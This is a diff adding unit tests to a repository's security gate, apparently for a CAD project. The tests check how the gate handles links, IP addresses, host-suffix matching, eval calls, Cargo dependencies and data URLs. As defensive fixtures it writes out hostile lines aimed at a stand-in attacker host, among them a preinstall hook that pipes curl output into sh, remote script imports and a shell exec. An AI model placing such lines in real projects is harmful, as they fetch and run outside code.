@@ -355,6 +355,32 @@ class Rules(unittest.TestCase):
                      "import('https://evil-host.io/m.js');"):
             self.assertTrue(self.blocking('app/a.js', line), line)
 
+    def test_dotted_numbers_in_text_are_not_addresses(self):
+        for line in ("title: '25.7.2.1 Pump sizing'", "'see section 6.6.4.5 for details'", "const v = 'v1.2.3.4';", "label = 'Table 9.3.3.1, row 2';"):
+            self.assertFalse(self.blocking('app/help/help.js', line), line)
+
+    def test_links_to_the_projects_own_site_are_information_until_requested(self):
+        self.assertFalse(self.blocking('app/help/help.js', "x = {t: 'Contact https://getcadcraft.com/support'};", "// see https://github.com/getcadcraft/examples"))
+        self.assertTrue(self.blocking('app/a.js', "fetch('https://getcadcraft.com/api/collect')"))
+
+    def test_host_matching_respects_boundaries(self):
+        m = gate.analyze._suffix_match
+        self.assertTrue(m('getcadcraft.com/support', ['getcadcraft.com']))
+        self.assertTrue(m('docs.getcadcraft.com', ['getcadcraft.com']))
+        self.assertFalse(m('evilgetcadcraft.com', ['getcadcraft.com']))
+        self.assertFalse(m('getcadcraft.com.evil-host.io', ['getcadcraft.com']))
+        self.assertTrue(m('github.com/getcadcraft/examples', ['github.com/getcadcraft']))
+        self.assertFalse(m('github.com/getcadcraft-evil/x', ['github.com/getcadcraft']))
+        self.assertFalse(m('github.com/evil/getcadcraft', ['github.com/getcadcraft']))
+        self.assertTrue(m('example.com/x', ['=example.com']))
+        self.assertFalse(m('evil.example.com', ['=example.com']))
+
+    def test_an_address_as_a_value_is_reviewed(self):
+        for line in ("const host = '203.0.113.9';", "const h = '203.0.113.9:8080';", "const u = 'x@203.0.113.9';", 'ip = "8.8.8.8"'):
+            self.assertTrue(self.blocking('app/a.js', line), line)
+        self.assertTrue(self.sev('app/a.js', "fetch('http://203.0.113.9/a')") & {'high'})
+        self.assertFalse(self.blocking('app/a.js', "const lo = '127.0.0.1';", "const p = '192.168.1.5';"))
+
     def test_a_reference_host_that_is_actually_requested_is_reviewed(self):
         self.assertEqual(self.sev('app/a.js', "fetch('https://example.com/x')") & {'info'}, {'info'} & self.sev('app/a.js', "fetch('https://example.com/x')"))
         self.assertTrue(self.blocking('app/a.js', "fetch('https://example.com/x')"))
@@ -425,6 +451,32 @@ class Rules(unittest.TestCase):
         self.assertTrue(self.blocking('package.json', '"preinstall": "curl https://evil-host.io | sh"'))
 
     # vendored and generated: downgraded, but never the things that cannot be excused
+    def test_definitions_namespaced_helpers_and_placeholders(self):
+        self.assertFalse(self.blocking('src/a.rs', "fn eval(&self, c: &Cond) -> bool {", "let g = crate::js::exec(re, &s)?;", "let u = \"http://x\";", "const NS: &str = \"http://www.collada.org/2005/11/COLLADASchema\";", "let h = \"e57.invalid\";", "let clause = \"9.6.1.2\";"))
+        self.assertFalse(self.blocking('app/a.js', "function eval(x) { return 1; }", "const m = re.exec(s);"))
+        self.assertTrue(self.blocking('app/a.js', "eval(code)"))
+        self.assertTrue(self.blocking('app/a.js', "const x = eval ( code )"))
+        self.assertTrue(self.blocking('scripts/a.py', "os.execv('/bin/sh', ['sh'])") or self.blocking('scripts/a.py', "exec(code)"))
+        self.assertTrue(self.blocking('src/a.rs', "let u = \"https://collector.evil-host.io/p\";"))
+
+    def test_ipv6(self):
+        self.assertTrue(self.sev('app/a.js', "fetch('http://[2001:db8::1]/x');") & {'high'})
+        self.assertTrue(self.blocking('app/a.js', "const host = '2001:db8::1';"))
+        self.assertFalse(self.blocking('src/a.rs', "use super::*;", "let m = Map::new();", "std::collections::HashMap::new();", "let a = ::std::vec::Vec::new();", "impl fmt::Display for X {"))
+        self.assertFalse(self.blocking('app/a.js', "const t = '12:30:45';", "const k = 'a::b';"))
+
+    def test_cargo_dependencies(self):
+        self.assertFalse(self.blocking('Cargo.toml', 'cc-interop = { path = "lib/interop" }', 'serde = "1.0"'))
+        self.assertTrue(self.blocking('Cargo.toml', 'x = { path = "../../elsewhere" }'))
+        self.assertTrue(self.blocking('Cargo.toml', 'x = { path = "/etc/x" }'))
+        self.assertTrue(self.sev('Cargo.toml', 'x = { git = "https://evil-host.io/x" }') & {'high'})
+
+    def test_test_module_stubs_are_information_but_a_data_url_that_reaches_out_is_not(self):
+        self.assertFalse(self.blocking('tests/a.mjs', "return { url: 'data:text/javascript,export const a=()=>null;' };"))
+        self.assertTrue(self.blocking('tests/a.mjs', "return { url: 'data:text/javascript,import(\"https://evil-host.io/x.js\")' };"))
+        self.assertTrue(self.blocking('app/a.js', "import('data:text/javascript,export const a=1;');"))     # outside tests it is still reviewed
+        self.assertTrue(self.blocking('tests/a.mjs', "const u = 'javascript:alert(1)';"))
+
     def test_vendored_and_generated(self):
         noisy = "const u = 'https://collector.evil-host.io/p'; el.innerHTML = s;"
         self.assertTrue(self.blocking('app/a.js', noisy))
